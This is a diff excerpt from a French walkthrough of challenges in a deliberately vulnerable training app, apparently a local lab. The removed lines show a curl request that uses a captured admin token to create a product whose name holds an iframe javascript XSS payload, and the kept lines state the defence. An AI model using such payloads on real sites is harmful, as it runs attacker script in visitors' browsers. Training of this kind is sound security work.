@@ -71,13 +71,6 @@ Deux chemins acceptes (flag code "Login Admin") :
 Prerequis : jeton administrateur (Niveau 3). Recuperer le jeton admin dans la requete de
 login (Burp), puis l'utiliser dans l'en-tete `Authorization: Bearer <jeton>`.
 
-- **Produit piege (API-only XSS).** En admin, creer un produit via l'API avec une charge
-  dans le nom, sans passer par le formulaire (qui filtrerait) :
-  ```bash
-  curl -X POST http://127.0.0.1:3001/api/Products \
-    -H 'Content-Type: application/json' -H 'Authorization: Bearer <JETON_ADMIN>' \
-    --data-binary '{"name":"<iframe src=\"javascript:alert(`xss`)\">","price":1,"description":"promo"}'
-  ```
   La fiche du produit execute alors le code chez tout visiteur. Defi "API-only XSS".
   Defense : encodage en sortie + validation/sanitisation cote serveur (ne pas se fier au
   filtrage du frontend, contournable via l'API).
